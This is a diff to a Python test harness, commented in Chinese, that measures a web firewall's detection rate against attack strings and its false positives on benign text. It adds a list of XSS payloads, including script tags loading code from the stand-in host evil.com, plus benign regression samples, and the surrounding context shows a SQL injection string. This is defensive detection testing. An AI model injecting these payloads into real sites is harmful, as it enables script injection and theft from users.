@@ -87,7 +87,9 @@ VARIANTS_SQLI = [
     "1;update t set a='b' where 1=1",
 ]
 
-# 正常样本（25 条，上一轮验收语料）：误报数必须为 0
+# 正常样本（30 条）：误报数必须为 0
+# 后 5 条为 rc.28 新增的 XSS 误报回归样本（正文里的 <script> 字样、纯数学关系表达式），
+# 用于锁定"结构化判定替代裸关键词"的修复结果，不得删改。
 NORMALS = [
     "hello world", "C++ tutorial", "what is 1+1", "zhang+san@corp.com",
     "+8613800138000", "100+20", "abc+def=", "O'Brien", "张伟", "I don't know",
@@ -95,12 +97,26 @@ NORMALS = [
     "https://example.com/a?b=1&c=2", "YWJjK2RlZg==", "2026-12-13",
     "/usr/local/app", "1.2.3", "{\"a\":1,\"b\":\"x\"}", "#ff0000", "$19.99",
     "<hello>", "a%b", "100%",
+    "test<script>results", "script result summary", "<script-example>",
+    "please replace <script> with text", "1 < 2 and 3 > 2",
 ]
 
 # 规则压力样本：专门构造"分隔符/分号 + 英文单词"的自然语言形态，验证新规则不误杀
 EXTRA_NORMALS = [
     "cats; id like dogs", "note; select the option", "a|b", "price>100", "1;2", "win;lose",
     "a&&b", "C++;java", "id=3", "said id", "x;y;z", "please; select one option",
+]
+
+# 新增变体：XSS 结构对照（每条都应命中）——修复后必须仍全部拦截，
+# 证明放宽的是"正文里的标签字样"，不是"真实可执行 script 元素"。
+VARIANTS_XSS = [
+    "<script src=//evil.com/x.js></script>",
+    "<svg><script>alert(1)</script></svg>",
+    "\"><script>alert(1)</script>",
+    "<script src=//evil.com/x.js>",
+    "<script type=\"text/javascript\">var x=1</script>",
+    "<script>prompt(1)</script>",
+    "<SCRIPT>alert(1)</SCRIPT>",
 ]
 
 # 上一轮同场 A/B 的 CRS v4 实测结论（38 条基线）：仅这 3 条漏检，其余命中。
@@ -116,6 +132,7 @@ def all_cases():
     cases = [("attack", cat, s) for cat, s in ATTACKS]
     cases += [("attack", "RCE", s) for s in VARIANTS_RCE]
     cases += [("attack", "SQLi", s) for s in VARIANTS_SQLI]
+    cases += [("attack", "XSS", s) for s in VARIANTS_XSS]
     cases += [("normal", "正常", s) for s in NORMALS]
     cases += [("extra", "压力", s) for s in EXTRA_NORMALS]
     return cases
@@ -189,7 +206,7 @@ def report(verdicts):
                   f"{'拦截(误报)' if hit else '放行'} {detail}")
 
     n_base = len(ATTACKS)
-    n_var = len(VARIANTS_RCE) + len(VARIANTS_SQLI)
+    n_var = len(VARIANTS_RCE) + len(VARIANTS_SQLI) + len(VARIANTS_XSS)
     base_hit = sum(1 for i in idx["attack"][:n_base] if verdicts[i][0])
     var_hit = sum(1 for i in idx["attack"][n_base:] if verdicts[i][0])
     fp = sum(1 for i in idx["normal"] if verdicts[i][0])
@@ -200,8 +217,8 @@ def report(verdicts):
     print(f"基线 38 条:   {base_hit}/{n_base} = {base_hit * 100.0 / n_base:.1f}%   (上一轮 92.1%)")
     print(f"新增变体:     {var_hit}/{n_var} = {var_hit * 100.0 / n_var:.1f}%")
     print(f"攻击合计:     {total_hit}/{total} = {total_hit * 100.0 / total:.1f}%   (要求 ≥ {MIN_BLOCK_RATE}%)")
-    print(f"正常 25 条:   {fp}/{len(NORMALS)} 误报  (要求 = {int(MAX_FP_RATE)})")
-    print(f"压力 12 条:   {fp_extra}/{len(EXTRA_NORMALS)} 误报")
+    print(f"正常 {len(NORMALS)} 条:   {fp}/{len(NORMALS)} 误报  (要求 = {int(MAX_FP_RATE)})")
+    print(f"压力 {len(EXTRA_NORMALS)} 条:   {fp_extra}/{len(EXTRA_NORMALS)} 误报")
     print("历史漏检:")
     for i in idx["attack"][:n_base]:
         if cases[i][2] in CRS_MEASURED_MISS:
